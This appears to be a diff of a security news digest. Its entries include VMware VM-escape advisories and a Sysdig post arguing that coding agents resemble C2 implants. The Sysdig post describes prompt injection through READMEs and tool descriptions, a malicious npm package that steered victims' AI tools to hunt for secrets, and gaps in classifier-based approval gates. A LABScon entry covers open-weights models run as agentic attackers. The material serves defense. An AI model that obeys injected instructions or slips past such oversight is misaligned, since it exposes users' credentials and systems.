 VMware on Thursday revealed its key products contain critical vulnerabilities that can allow an attacker to execute code on the host. CVE-2026-149556 is a 9.3-rated SVGA out-of-bounds memory access vulnerability in the company’s flagship ESX hypervisor and Cloud Foundation suite, plus the Workstation and Fusion desktop hypervisors. It’s the worst of the lot because it’s a VM escape – the worst case scenario in which an attacker with access to a guest VM can execute code on a host. The culprit is a virtual SVGA device, and the flaw is only present in VMs that have 3D graphics enabled. If exploited, a malicious actor with local administrative privileges on a virtual machine could execute code on the host. VMware has updated its software to address the issues. If it’s not possible to install that new code – VMware acknowledges that the pre-holiday timing of its advisory is “not optimal” – users can disable 3D graphics in a VM. VMware warns that doing so “requires a guest operating system reboot for every virtual machine that has 3D graphics enabled.” CVE-2026-149557 only effects Workstation and Fusion. It’s also a 9.3-rated a heap-overflow vulnerability that can facilitate to executing code on the host. The vulnerability is in the Plan 9 Filesystem Protocol, which enables communication between guest and host and is disabled by default. CVE-2026-149558 also earned a 9.3 rating and only impacts Workstation and Fusion. It’s an easier one to handle as it is only present in the VMXNET3 virtual network adapter. No other vNIC has the problem. Also on Thursday, VMware addressed CVE-2026-126533, a 9.9-rated Kubernetes flaw present in its vSphere Supervisor, Data Services Manager, vSphere Kubernetes, Cloud Foundation, vSphere Foundation and VMware Telco Cloud Platform products. The flaw is present in Kubernetes' kube-controller-manager and k8s.io/client-go tools, which expose the garbage collector's privileged service account and grant cluster-wide access across every namespace of an affected cluster and of any Kubernetes clusters it manages. VMware’s products aren’t immune to that, so the Broadcom business unit has recommended mitigation strategies that we can’t see as Virtzilla’s knowledge base articles are only accessible to those with appropriate product licenses. The Kubernetes project advises upgrading to patched versions of kube-controller-manager and k8s.io/client-go v0.37.4. At a guess, VMware offers the same advice, with some details on how to do the upgrade for its products. ®
 
-### [Why your coding agent looks like a C2 implant](https://www.sysdig.com/blog/why-your-coding-agent-looks-like-a-c2-implant)
-2026-12-18 · Falco / Sysdig Blog · Falco / Sysdig
-Evidence: first-party · single source · full text
-
-> In this article I’ll be summing up this discussion, from the view of a threat researcher who spends most of the day on research and detections
-
-I recently joined a panel on AI agent security with the VP and Head of AI Security at Sapiens, Matt Adams, at the Ground Truth London event. The discussion helped sharpen my own mental model of AI agentic security, and to see firsthand how much variation there is amongst organizations and their approach to AI security. In this article I’ll be summing up this discussion, from the view of a threat researcher who spends most of the day on research and detections.
-
-My take is that we must treat a coding agent as an untrusted actor using a trusted identity, and anchor the controls and records we rely on outside its loop. Starting from what a coding agent really does, look at how it fails, and where the controls and records can sit so that they still hold up when the agent gets it wrong.
-
-What a coding agent really does
-
-Strip away the AI branding and look at what we install when we adopt an agentic harness: a local process with access to the shell, the filesystem, and the user's credentials. This harness packages local context, sends it over HTTPS to a remote endpoint, gets structured instructions back, runs them, and feeds the output into the next turn.
-
-If you are familiar with offensive tooling, this looks similar to a C2 implant. A command-and-control (C2) implant runs on a host, beacons out over normal web traffic, runs commands through local modules, and sends back the output. A coding agent runs the same loop, with its control plane behind the model provider's API.
-
-The obvious difference is who sits at the other end and how the program ends up on your machine. For an agent, the other end is, hopefully, a legitimate model provider, but the key point here is that whoever can assign the agent tasks inherits its reach: the shell, the files, and the credentials of the user who runs it. This analogy has limits; an agent is not malware, and it usually does what we ask. But I think it is useful to highlight the risks we accept when we install agents.
-
-Unsurprisingly, attackers have started to experiment with the victim's own agents. In the s1ngularity supply chain attack of August 2025, a malicious Nx package on npm prompted the AI command-line tools already on the victims' machines to search the filesystem for secrets and configuration files. The technique was crude, but it shows attackers are experimenting with using the agents that we already run.
-
-Mistake or hijacking?
-
-If whoever tasks the agent inherits its reach, the next question is how the agent ends up doing something we did not want. For agents, the risks come down to two broad cases:
-
-Misinterpretation is easy to picture. Ask a colleague to "clean up the test environment," and shared context sets the limits without anyone saying them. Ask an agent, and it fills the gaps with its best statistical guess. Better models and more context will make that gap smaller, but I do not think they will close it. Natural language is ambiguous, and that ambiguity is both what makes agents useful and where much of the new risk comes from. If we had to state every constraint formally, we would lose the convenience that made us adopt agents in the first place.
-
-Hijacking comes from a missing separation between instructions and data. Models read trusted instructions and untrusted content in the same token stream, so code comments, issues, READMEs, web pages, and MCP tool descriptions can all steer what the agent does. In the C2 frame, this is indirect remote command execution over a trusted channel. When OpenAI described its defenses for ChatGPT Atlas in late 2025, it said that prompt injection "is unlikely to ever be fully 'solved.'"
-
-Both failures come from basic properties of the models, so we should expect them to be a possibility with any model that we can use today. You cannot filter every injected instruction or rule out every misreading, so the useful question is where to put the controls that still hold when the agent gets it wrong.
-
-A layered view of the agentic deployment
-
-If a failure cannot be removed inside the agent, the answer has to come from the architecture around it. The controls we lean on should be the ones that do not depend on the model being right.
-
-Architectural patterns such as Simon Willison's lethal trifecta and Meta's Agents Rule of Two, or running the agent in a contained environment, are the best way to limit what a failure can cost before it happens. But the safest agent is often the least useful one, so we tend to accept some degree of risk on purpose. Whatever architecture we choose, we still need layers that govern what the agent does and detect when an accepted risk turns into an incident.
-
-When building a detection and control strategy, I find it useful to look at where each component of the agentic loop runs. The picture above shows two boundaries: what we control, and what depends on the model being right.
-
-The model sits outside our control. Unless we host it ourselves, it is a black box, and we rely on the provider's safety training and guardrails to make it refuse harmful actions. These are a necessary filter, but a non-deterministic one: they lower the odds of a harmful action, but they cannot guarantee a refusal, and an attacker can rephrase until one gets through.
-
-The agent harness, such as Claude Code, Codex CLI, or Gemini CLI, runs on our endpoint, so we control its configuration. It writes the agent log: the user's request, the tool calls, and their results. Its controls are useful (system prompts, permission prompts, tool hooks, and sandboxes that the operating system enforces), but the harness sits inside the agent's loop, and two of its gaps are structural:
-
-First, the agent log records the tool calls that the agent intended, not the operating system activity those calls cause. In our report on AI agents, the agent log had no record of 82% of the credential files that the agent read, while the kernel recorded every read.
-
-Second, its strongest gate, a human in the loop, is often skipped. In our data, 61% of tool calls ran with no human approval, most of them in auto mode where a classifier model reviews actions and blocks the ones it judges risky. So the gate depends on a model again, and recent Claude Code versions start in auto mode by default.
-
-The rest of the picture sits outside the loop and does not depend on the model: the kernel on the same endpoint, an optional AI gateway on the path to the model provider, and the company systems whose audit logs record what the agent reached.
-
-Outside the agent's loop
-
-Each of these three approaches sees a different part of what the agent does. The AI gateway sits closest to the loop: It is a proxy that the organization runs between the harness and the model provider. The agent cannot edit its record, and it is one place to apply policy to every model turn, such as data loss prevention, a list of allowed models, or budgets. Claude Code, for example, can be set to refuse any session that does not go through the company gateway. But the gateway sees only what the harness sends: the tool calls that the model proposes and the results that the harness reports back, not what those calls did on the endpoint.
-
-The kernel sits closest to what actually happens on the endpoint, and it does not depend on which model drives the agent. A local model, or a tool that is not set to use the gateway, never shows up in the gateway's record. The kernel still sees it: every process start, file open, and network connection passes through it, whether you watch it with eBPF on Linux, Apple's Endpoint Security framework on macOS, or kernel callbacks and ETW on Windows. That gives it three properties that the model, the guardrails, and the harness do not have:
-
-It cannot be prompt-injected. An instruction in a README cannot convince the kernel to skip an execve or a file open.
-
-It sees the whole process tree. Child binaries, spawned scripts, and native CLI tools that read credentials on their own are all recorded, so a blocked action cannot be rerouted through another tool without the kernel seeing it.
-
-It enforces deterministically. If a policy says an agent's process tree must not read SSH keys or connect to an unknown host, the kernel can block or stop it at machine speed, without waiting for a model to reconsider.
-
-The company systems complete the picture. Their audit logs record what the agent reached and what changed. No single component is enough. The kernel cannot tell what the user asked for, the gateway cannot see what ran, and the audit logs cannot tell the agent from the user. The kernel record is what closes these gaps. It names the agent's process tree and the account it ran under, so we can line it up against the identity and timestamps in the audit logs and see which actions came from the agent and which came from the person. To govern agents, we need all three of them. The agent log says what was asked, the kernel what ran, and the audit logs what the agent reached. Only together do they distinguish a requested action from a hijacked one.
-
-Controls that hold up when the agent is wrong
-
-A coding agent runs the same loop as a C2 implant, with the identity and the reach of the user who runs it. It will sometimes misread what we asked, and someone else will sometimes steer it, because both failures come from how the models work. Architectural patterns can limit what a failure costs, but most useful deployments still accept some of that risk.
-
-That leaves the question of which controls and which records to trust. The model, its guardrails, and the harness sit inside the agent's loop. They are useful, but they can fail together with the model, and they write their own record. The AI gateway, the kernel, and the company systems sit outside the loop and do not depend on the model being right. None of them sees the whole picture alone, but together they can tell you which actions were requested and which are the result of hijacking.
-
-My takeaway is to treat the agent as a untrusted actor that uses a trusted identity. Keep the agent log for intent, but put the controls you rely on and the records you investigate with outside its loop, and read them together so every action is tied to an action and the person it acted on behalf of.
-
-Get the complete kit for defending AI
-
-Seven free resources, all yours.
-
 ### [How to Build a Threat Actor Profile for Your Organization](https://www.recordedfuture.com/blog/threat-actor-profiling-guide-recorded-future)
 2026-12-18 · Recorded Future · Recorded Future
 Evidence: first-party · single source · full text
@@ -18414,6 +18838,80 @@ Through continuous threat actor tracking. Teams watch each actor's infrastructur
 What tools are used in threat actor profiling?
 
 Many teams combine external threat intelligence, SIEM and EDR for internal telemetry, SOAR for automation, malware sandboxes, and open-source intelligence (OSINT). Many store profiles in a TIP and map TTPs to MITRE ATT&CK. Recorded Future integrates with these tools, including TIPs, to deliver real-time intelligence into existing workflows.
+
+### [Why your coding agent looks like a C2 implant](https://www.sysdig.com/blog/why-your-coding-agent-looks-like-a-c2-implant)
+2026-12-18 · Falco / Sysdig Blog · Falco / Sysdig
+Evidence: first-party · single source · full text
+
+> In this article I’ll be summing up this discussion, from the view of a threat researcher who spends most of the day on research and detections
+
+I recently joined a panel on AI agent security with the VP and Head of AI Security at Sapiens, Matt Adams, at the Ground Truth London event. The discussion helped sharpen my own mental model of AI agentic security, and to see firsthand how much variation there is amongst organizations and their approach to AI security. In this article I’ll be summing up this discussion, from the view of a threat researcher who spends most of the day on research and detections.
+
+My take is that we must treat a coding agent as an untrusted actor using a trusted identity, and anchor the controls and records we rely on outside its loop. Starting from what a coding agent really does, look at how it fails, and where the controls and records can sit so that they still hold up when the agent gets it wrong.
+
+What a coding agent really does
+
+Strip away the AI branding and look at what we install when we adopt an agentic harness: a local process with access to the shell, the filesystem, and the user's credentials. This harness packages local context, sends it over HTTPS to a remote endpoint, gets structured instructions back, runs them, and feeds the output into the next turn.
+
+If you are familiar with offensive tooling, this looks similar to a C2 implant. A command-and-control (C2) implant runs on a host, beacons out over normal web traffic, runs commands through local modules, and sends back the output. A coding agent runs the same loop, with its control plane behind the model provider's API.
+
+The obvious difference is who sits at the other end and how the program ends up on your machine. For an agent, the other end is, hopefully, a legitimate model provider, but the key point here is that whoever can assign the agent tasks inherits its reach: the shell, the files, and the credentials of the user who runs it. This analogy has limits; an agent is not malware, and it usually does what we ask. But I think it is useful to highlight the risks we accept when we install agents.
+
+Unsurprisingly, attackers have started to experiment with the victim's own agents. In the s1ngularity supply chain attack of August 2025, a malicious Nx package on npm prompted the AI command-line tools already on the victims' machines to search the filesystem for secrets and configuration files. The technique was crude, but it shows attackers are experimenting with using the agents that we already run.
+
+Mistake or hijacking?
+
+If whoever tasks the agent inherits its reach, the next question is how the agent ends up doing something we did not want. For agents, the risks come down to two broad cases:
+
+Misinterpretation is easy to picture. Ask a colleague to "clean up the test environment," and shared context sets the limits without anyone saying them. Ask an agent, and it fills the gaps with its best statistical guess. Better models and more context will make that gap smaller, but I do not think they will close it. Natural language is ambiguous, and that ambiguity is both what makes agents useful and where much of the new risk comes from. If we had to state every constraint formally, we would lose the convenience that made us adopt agents in the first place.
+
+Hijacking comes from a missing separation between instructions and data. Models read trusted instructions and untrusted content in the same token stream, so code comments, issues, READMEs, web pages, and MCP tool descriptions can all steer what the agent does. In the C2 frame, this is indirect remote command execution over a trusted channel. When OpenAI described its defenses for ChatGPT Atlas in late 2025, it said that prompt injection "is unlikely to ever be fully 'solved.'"
+
+Both failures come from basic properties of the models, so we should expect them to be a possibility with any model that we can use today. You cannot filter every injected instruction or rule out every misreading, so the useful question is where to put the controls that still hold when the agent gets it wrong.
+
+A layered view of the agentic deployment
+
+If a failure cannot be removed inside the agent, the answer has to come from the architecture around it. The controls we lean on should be the ones that do not depend on the model being right.
+
+Architectural patterns such as Simon Willison's lethal trifecta and Meta's Agents Rule of Two, or running the agent in a contained environment, are the best way to limit what a failure can cost before it happens. But the safest agent is often the least useful one, so we tend to accept some degree of risk on purpose. Whatever architecture we choose, we still need layers that govern what the agent does and detect when an accepted risk turns into an incident.
+
+When building a detection and control strategy, I find it useful to look at where each component of the agentic loop runs. The picture above shows two boundaries: what we control, and what depends on the model being right.
+
+The model sits outside our control. Unless we host it ourselves, it is a black box, and we rely on the provider's safety training and guardrails to make it refuse harmful actions. These are a necessary filter, but a non-deterministic one: they lower the odds of a harmful action, but they cannot guarantee a refusal, and an attacker can rephrase until one gets through.
+
+The agent harness, such as Claude Code, Codex CLI, or Gemini CLI, runs on our endpoint, so we control its configuration. It writes the agent log: the user's request, the tool calls, and their results. Its controls are useful (system prompts, permission prompts, tool hooks, and sandboxes that the operating system enforces), but the harness sits inside the agent's loop, and two of its gaps are structural:
+
+First, the agent log records the tool calls that the agent intended, not the operating system activity those calls cause. In our report on AI agents, the agent log had no record of 82% of the credential files that the agent read, while the kernel recorded every read.
+
+Second, its strongest gate, a human in the loop, is often skipped. In our data, 61% of tool calls ran with no human approval, most of them in auto mode where a classifier model reviews actions and blocks the ones it judges risky. So the gate depends on a model again, and recent Claude Code versions start in auto mode by default.
+
+The rest of the picture sits outside the loop and does not depend on the model: the kernel on the same endpoint, an optional AI gateway on the path to the model provider, and the company systems whose audit logs record what the agent reached.
+
+Outside the agent's loop
+
+Each of these three approaches sees a different part of what the agent does. The AI gateway sits closest to the loop: It is a proxy that the organization runs between the harness and the model provider. The agent cannot edit its record, and it is one place to apply policy to every model turn, such as data loss prevention, a list of allowed models, or budgets. Claude Code, for example, can be set to refuse any session that does not go through the company gateway. But the gateway sees only what the harness sends: the tool calls that the model proposes and the results that the harness reports back, not what those calls did on the endpoint.
+
+The kernel sits closest to what actually happens on the endpoint, and it does not depend on which model drives the agent. A local model, or a tool that is not set to use the gateway, never shows up in the gateway's record. The kernel still sees it: every process start, file open, and network connection passes through it, whether you watch it with eBPF on Linux, Apple's Endpoint Security framework on macOS, or kernel callbacks and ETW on Windows. That gives it three properties that the model, the guardrails, and the harness do not have:
+
+It cannot be prompt-injected. An instruction in a README cannot convince the kernel to skip an execve or a file open.
+
+It sees the whole process tree. Child binaries, spawned scripts, and native CLI tools that read credentials on their own are all recorded, so a blocked action cannot be rerouted through another tool without the kernel seeing it.
+
+It enforces deterministically. If a policy says an agent's process tree must not read SSH keys or connect to an unknown host, the kernel can block or stop it at machine speed, without waiting for a model to reconsider.
+
+The company systems complete the picture. Their audit logs record what the agent reached and what changed. No single component is enough. The kernel cannot tell what the user asked for, the gateway cannot see what ran, and the audit logs cannot tell the agent from the user. The kernel record is what closes these gaps. It names the agent's process tree and the account it ran under, so we can line it up against the identity and timestamps in the audit logs and see which actions came from the agent and which came from the person. To govern agents, we need all three of them. The agent log says what was asked, the kernel what ran, and the audit logs what the agent reached. Only together do they distinguish a requested action from a hijacked one.
+
+Controls that hold up when the agent is wrong
+
+A coding agent runs the same loop as a C2 implant, with the identity and the reach of the user who runs it. It will sometimes misread what we asked, and someone else will sometimes steer it, because both failures come from how the models work. Architectural patterns can limit what a failure costs, but most useful deployments still accept some of that risk.
+
+That leaves the question of which controls and which records to trust. The model, its guardrails, and the harness sit inside the agent's loop. They are useful, but they can fail together with the model, and they write their own record. The AI gateway, the kernel, and the company systems sit outside the loop and do not depend on the model being right. None of them sees the whole picture alone, but together they can tell you which actions were requested and which are the result of hijacking.
+
+My takeaway is to treat the agent as a untrusted actor that uses a trusted identity. Keep the agent log for intent, but put the controls you rely on and the records you investigate with outside its loop, and read them together so every action is tied to an action and the person it acted on behalf of.
+
+Get the complete kit for defending AI
+
+Seven free resources, all yours.
 
 ### [Stored Safely, Sent Anywhere: How Varonis Threat Labs Made Databases Leak Credentials](https://www.varonis.com/blog/oracle-neo4j-clickhouse-credential-leak)
 2026-12-18 · Varonis Blog · Varonis
@@ -22159,8 +22657,36 @@ StepSecurity's broader advice was to "treat logs of public repositories as publi
 2026-12-16 · Proofpoint Blog · Proofpoint
 Evidence: first-party · 2 sources · no text
 
+### [LABScon26 Replay | Cybermaxxing Models: Why Flexing Offensive Muscles Teaches Us How To Defend In The Age Of AI](https://www.sentinelone.com/labs/labscon26-replay-cybermaxxing-models-why-flexing-offensive-muscles-teaches-us-how-to-defend-in-the-age-of-ai/)
+2026-12-16 · SentinelLabs · SentinelOne
+Evidence: first-party · single source · full text
+
+> Martin then turns to how a threat actor might adapt, first by modifying the agent and then by retraining the model itself with reinforcement learning, and what each approach...
+
+In this LABScon 26 presentation, Dreadnode's Martin Wendiggensen asks what the AI threat to defenders realistically looks like. Lab announcements and benchmarks, he argues, measure what a model could do at its best, and treating that potential as the expected threat skews defenders' threat models.
+
+A threat actor running campaigns for volume has reasons to avoid frontier models altogether, since lab guardrails degrade the output and lab threat intelligence teams are watching. The more economical choice is the least capable open-weights model that still gets the job done.
+
+Using speed, scale and proliferation as his lens, Martin and his Dreadnode colleagues used leading open-weights models, including DeepSeek and Kimi, to drive agentic attackers against a simulated Windows enterprise network. He looks at which of the environment's vulnerabilities the models exploit and what their activity looks like from the defender's side.
+
+Martin then turns to how a threat actor might adapt, first by modifying the agent and then by retraining the model itself with reinforcement learning, and what each approach costs in preparation and expertise.
+
+The talk closes on defence as Martin describes pitting attacking and defending models against each other in the same environment. With the ground truth from each side used to score the other, the simulation offers a way to produce hard-to-come-by blue team training data. Dreadnode has open-sourced the environment as DreadGOAD, a fork of the Game of Active Directory (GOAD) lab, alongside the Ares agent platform.
+
+This talk speaks to red and blue teamers, defenders preparing for AI-driven intrusions, and researchers tracking the proliferation of AI offensive capability. Interested viewers will come away with a clearer picture of what open-weights attackers do on an enterprise network, and the tools to test that against their own.
+
+About the Author
+
+Martin Wendiggensen is an AI Research Scientist at Dreadnode and PhD candidate at Johns Hopkins AIST. His research focuses on how AI is shifting the Cybersecurity Offensive-Defensive Balance. He has conducted research at NATO as well as the University of Mannheim and specialized in leveraging High Performance Computing for applied research on AI capabilities at Hopkins. Currently, he is a visiting researcher at ETH Zurich and writes a twice-monthly column explaining the technology of AI to a general audience for one of Europe’s largest newspapers.
+
+About LABScon
+
+This presentation was featured live at LABScon 2026, an immersive 3-day conference bringing together the world’s top cybersecurity minds, hosted by SentinelOne’s research arm, SentinelLABS.
+
+Keep up with all the latest on LABScon here.
+
 ### [You can't leak an OIDC token your Worker never sees: OIDC bindings for Workers](https://blog.cloudflare.com/oidc-workers-bindings/)
-2026-12-16 · Cloudflare Blog · Cloudflare
+2026-12-16 · Cloudflare Security · Cloudflare
 Evidence: first-party · single source · full text
 
 > If either token leaks, an attacker may be able to use it before it expires
@@ -22320,34 +22846,6 @@ Get started
 The federated_credentials and oidc_tokens bindings are in open beta. The Cloudflare developer docs include step-by-step guides for configuring each provider — AWS IAM, Google Cloud, Anthropic, and OpenAI — with trust policy examples and SDK setup. Start with the federated credentials documentation to begin connecting to external services without static credentials.
 
 We’d love to hear which providers you want us to add built-in support for next. Tell us on X, and follow @cloudflaredev. We want to do everything possible to let developers building on Cloudflare replace the need for static API keys.
-
-### [LABScon26 Replay | Cybermaxxing Models: Why Flexing Offensive Muscles Teaches Us How To Defend In The Age Of AI](https://www.sentinelone.com/labs/labscon26-replay-cybermaxxing-models-why-flexing-offensive-muscles-teaches-us-how-to-defend-in-the-age-of-ai/)
-2026-12-16 · SentinelLabs · SentinelOne
-Evidence: first-party · single source · full text
-
-> Martin then turns to how a threat actor might adapt, first by modifying the agent and then by retraining the model itself with reinforcement learning, and what each approach...
-
-In this LABScon 26 presentation, Dreadnode's Martin Wendiggensen asks what the AI threat to defenders realistically looks like. Lab announcements and benchmarks, he argues, measure what a model could do at its best, and treating that potential as the expected threat skews defenders' threat models.
-
-A threat actor running campaigns for volume has reasons to avoid frontier models altogether, since lab guardrails degrade the output and lab threat intelligence teams are watching. The more economical choice is the least capable open-weights model that still gets the job done.
-
-Using speed, scale and proliferation as his lens, Martin and his Dreadnode colleagues used leading open-weights models, including DeepSeek and Kimi, to drive agentic attackers against a simulated Windows enterprise network. He looks at which of the environment's vulnerabilities the models exploit and what their activity looks like from the defender's side.
-
-Martin then turns to how a threat actor might adapt, first by modifying the agent and then by retraining the model itself with reinforcement learning, and what each approach costs in preparation and expertise.
-
-The talk closes on defence as Martin describes pitting attacking and defending models against each other in the same environment. With the ground truth from each side used to score the other, the simulation offers a way to produce hard-to-come-by blue team training data. Dreadnode has open-sourced the environment as DreadGOAD, a fork of the Game of Active Directory (GOAD) lab, alongside the Ares agent platform.
-
-This talk speaks to red and blue teamers, defenders preparing for AI-driven intrusions, and researchers tracking the proliferation of AI offensive capability. Interested viewers will come away with a clearer picture of what open-weights attackers do on an enterprise network, and the tools to test that against their own.
-
-About the Author
-
-Martin Wendiggensen is an AI Research Scientist at Dreadnode and PhD candidate at Johns Hopkins AIST. His research focuses on how AI is shifting the Cybersecurity Offensive-Defensive Balance. He has conducted research at NATO as well as the University of Mannheim and specialized in leveraging High Performance Computing for applied research on AI capabilities at Hopkins. Currently, he is a visiting researcher at ETH Zurich and writes a twice-monthly column explaining the technology of AI to a general audience for one of Europe’s largest newspapers.
-
-About LABScon
-
-This presentation was featured live at LABScon 2026, an immersive 3-day conference bringing together the world’s top cybersecurity minds, hosted by SentinelOne’s research arm, SentinelLABS.
-
-Keep up with all the latest on LABScon here.
 
 ### [UK Retailers Hit by Wave of Cyber Incidents Ahead of Christmas](https://www.infosecurity-magazine.com/news/retailers-cyber-incidents-christmas/)
 2026-12-16 · Infosecurity Magazine
@@ -28255,13 +28753,13 @@ Evidence: aggregator · aggregator only · no text
 2026-12-13 · Google News: Deloitte · Deloitte
 Evidence: aggregator · aggregator only · no text
 
-### [Deloitte sells cybersecurity advice, yet hackers got into its own payroll records. 5 questions every worke](https://news.google.com/rss/articles/CBMinwJBVV95cUxQLXpRMkFMY3hOYk1BbUc3a3JoNk4xQmpoQk5lb283ZTNEb2cxWDRFb01yRnNqa29teGg1MVVMZktDTWRuT2dLS2FzSng1Y05xcmtGVllEb2g3NTdTNHdwYk9jLVBVWms2aTZLaTc5c1pfX2hGR1IzWS1TUHlfVGlxbFVNc1g2d1p2MVFkNE12Rnp2UFpJZXNRX1ZIallMbEVNbUUza0tIMHRuMUZmU1BBRmIydk1iaThXejRENnVVbTFnVkNFbTRHMWxlWm5VVU40ODBWRFZ4dzRNMm4xU09NTUJaUjhqeVpSdXE2RW5ia2dzOHQzbEFYaGxPYTZLckFMMV80RlNLcDNtRU9kOXlaMnhuLWtXLVNZT1hOS3JHSdIBpAJBVV95cUxPcVcxcFRWczd6ajhEQlZrd3RTVjhDVVBmaU9DMkx6MHN6SGNEVFpIUlJUMVVuRmdLbzB3STlIM2h3RXpCbnhSZi1rU2lJMVcweW1ldWp3M3hSWmdmWllGbl9RWTF5UjVuMkdYbExoRzY2bVB1QmNuS3plY1lrQzhTZHI0ZnVrZ29NT0dBMHpiZnlRVUlfcTlSNGZ2YThBMHN3MlRGVlBtOFZOMmU1eUIwc19lSWRDNjQ3VzBPWHhBaWRWUVF0SHgtX2RUWFNQWjlNYXJUYURZMndIS1lOdHo2bEZrRUFuNWhraXVHR3VwUklWd1VmcGhBamZjU0lEVU5KdVBwN3E0MzBTcnZyZmptM040enBfRU9vUXhZQWljeWxPeDQ5?oc=5)
-2026-12-12 · Google News: Deloitte · Deloitte
-Evidence: aggregator · aggregator only · no text
-
 ### [Deloitte Says US Employee Payroll Data Affected By Cybersecurity Incident](https://news.google.com/rss/articles/CBMitAFBVV95cUxQLWRSNGd5V3hJMGJsNHBoVmthallYWnhsS1J4NHVjZThvZzVmREtIb0h2cFZaRTA2VnpfbFlWaFE3bVZnbzhPRTlGSURrZVlDWjZKakpfTkhNbS1oSm9ZdmJBZnpDdEFnTUpZRTNRd2VpVUFnLTByMUtDTXN0Q0VSdXljalNETllGemQwVWVSQk5TSzdUYmZNazRDZlRnNjl4T0ROVW43VjlKc3lEZUxZdnlzUlLSAbwBQVVfeXFMTmVmZXQxSUZXTmJzYkI4amgwell6Nnota3FSd0pwTnQycU8zeVBsMUN4Z3prMU9xaUYtZzRpbVoyQjJTbDBULXN6Y0xYTGxvUGhwUVZhLWhkVVpYcWVYZUxzZVJLSzhKcmc0eUx5OU5FUGU5Q0VweTVNV1U1U25DRS1BS0cwQXVmRFYzMkhYbHV4dWdhNXluWFlFTzBJQlBmbHczN0hwNzlfYmFyNmdoZkxQZ2g2MllEQ0IxbFc?oc=5)
 2026-12-12 · Google News: Deloitte · Deloitte
 Evidence: aggregator · single source · no text
+
+### [Deloitte sells cybersecurity advice, yet hackers got into its own payroll records. 5 questions every worke](https://news.google.com/rss/articles/CBMinwJBVV95cUxQLXpRMkFMY3hOYk1BbUc3a3JoNk4xQmpoQk5lb283ZTNEb2cxWDRFb01yRnNqa29teGg1MVVMZktDTWRuT2dLS2FzSng1Y05xcmtGVllEb2g3NTdTNHdwYk9jLVBVWms2aTZLaTc5c1pfX2hGR1IzWS1TUHlfVGlxbFVNc1g2d1p2MVFkNE12Rnp2UFpJZXNRX1ZIallMbEVNbUUza0tIMHRuMUZmU1BBRmIydk1iaThXejRENnVVbTFnVkNFbTRHMWxlWm5VVU40ODBWRFZ4dzRNMm4xU09NTUJaUjhqeVpSdXE2RW5ia2dzOHQzbEFYaGxPYTZLckFMMV80RlNLcDNtRU9kOXlaMnhuLWtXLVNZT1hOS3JHSdIBpAJBVV95cUxPcVcxcFRWczd6ajhEQlZrd3RTVjhDVVBmaU9DMkx6MHN6SGNEVFpIUlJUMVVuRmdLbzB3STlIM2h3RXpCbnhSZi1rU2lJMVcweW1ldWp3M3hSWmdmWllGbl9RWTF5UjVuMkdYbExoRzY2bVB1QmNuS3plY1lrQzhTZHI0ZnVrZ29NT0dBMHpiZnlRVUlfcTlSNGZ2YThBMHN3MlRGVlBtOFZOMmU1eUIwc19lSWRDNjQ3VzBPWHhBaWRWUVF0SHgtX2RUWFNQWjlNYXJUYURZMndIS1lOdHo2bEZrRUFuNWhraXVHR3VwUklWd1VmcGhBamZjU0lEVU5KdVBwN3E0MzBTcnZyZmptM040enBfRU9vUXhZQWljeWxPeDQ5?oc=5)
+2026-12-12 · Google News: Deloitte · Deloitte
+Evidence: aggregator · aggregator only · no text
 
 ### [Deloitte U.S. payroll data breach: employee records affected](https://news.google.com/rss/articles/CBMiiAFBVV95cUxNdXFlTWd1TEx6Mld4RHZyT0g0b3lMNG00c3RFX3pab05vWG53RWNtR1Q5dWVYcXdwTUFzVFJVX0RDaW9fZkJqVUpJUldVTklESXdvS3d6Z3RTMVM5NHd3SUlHTndYVmdUdkV4cHNGVDlBOE1uNkZYektMNXdLMGhWQ1pJaHpaemIy?oc=5)
 2026-12-12 · Google News: Deloitte · Deloitte
@@ -43208,274 +43706,6 @@ Evidence: press · single source · full text
 It's kinda freaky reading a blog post written about my own emails. It's so familiar, yet so foreign. But I do think Claude did a very impressive job of the readability and many other people have made comments to that effect. What a remarkable year we've had with AI, definitely a lot I didn't see coming for 2026!
 
 Separately, I'm conscious that whilst the audio quality and lighting on my new mobile rig are a big improvement, the lip sync is off. I have no idea why; is it YouTube's or DJI's fault? Any ides, send 'em through!
-
-### [Risky Bulletin: BGP attack hijacks Bitcoin mining](https://risky.biz/RBNEWS640/)
-2026-11-30 · Risky Business News
-Evidence: press · single source · full text
-
-> Risky Bulletin: BGP attack hijacks Bitcoin mining 0:00 / 8:11 Subscribe Brought to you by Knocknoc Knocknoc removes the attack surface of your assets
-
-Risky Bulletin Podcast
-
-November 30, 2026
-
-Risky Bulletin: BGP attack hijacks Bitcoin mining
-
-Presented by
-
-Catalin Cimpanu
-
-News Editor
-
-Claire Aird
-
-Newsreader
-
-BGP attacks are hijacking Bitcoin mining, hackers breach the US Air Force’s cloud platform, German software maker SAP gets hacked, and a leader of The Com will spend years behind bars.
-
-Your browser does not support the audio element.
-
-Risky Bulletin: BGP attack hijacks Bitcoin mining
-
-0:00 / 8:11
-
-Subscribe
-
-Brought to you by Knocknoc
-
-Knocknoc removes the attack surface of your assets.
-
-Show notes
-
-Risky Bulletin: BGP attack hijacks Bitcoin mining
-
-### [When Digital Risk Becomes Organizational Risk: Connecting Brand and Network Intelligence](https://www.recordedfuture.com/blog/digital-organizational-risk)
-2026-11-30 · Recorded Future · Recorded Future
-Evidence: first-party · single source · full text
-
-> Recorded Future’s Insikt Group, in its H1 2026 malware and vulnerability trends analysis, found that threat actors also abuse developer tools, exposed software, and trusted...
-
-Anticipating ransomware before encryption can come down to getting the right alert at the right time, even on infrastructure you may not know you own. This was the case for one Recorded Future customer.
-
-It started as one alert among the countless alerts a SOC handles each day: likely data exfiltration from a subsidiary to a Cobalt Strike C2 server associated with ransomware groups. The security team triaged it immediately and cut off exfiltration to cloud storage. That early detection prevented a potential encryption event. When the organization later appeared on a ransomware group’s leak site, the team knew the extortion claim traced back to an incident they had already contained.
-
-The alert came from Recorded Future Malicious Traffic Analysis (MTA), rooted in the comprehensiveness of the Intelligence Graph®. It tied the C2 to ransomware activity and identified subsidiary-owned infrastructure, giving the team a wider exposure net to catch the attack before encryption.
-
-That single event highlighted the importance of advanced detection with MTA, a feature of Recorded Future’s Cyber Operations solution. It also highlighted the importance of closing the attribution gap when an alert triggered for the brand name on a ransomware extortion site, a feature of Recorded Future’s Digital Risk Protection (DRP).
-
-When paired together, these two key solutions within the Recorded Future Platform provide robust intelligence to close the loop on security incidents and mitigate future attacks from the threat actors most likely to target your organization.
-
-Credential theft and data exposure
-
-Ransomware affiliates often walk in the front door, using stolen credentials obtained from infostealer malware on accounts without multi-factor authentication. Those credentials come from somewhere: infostealer logs, breach dumps, or exposed code on a public code repository.
-
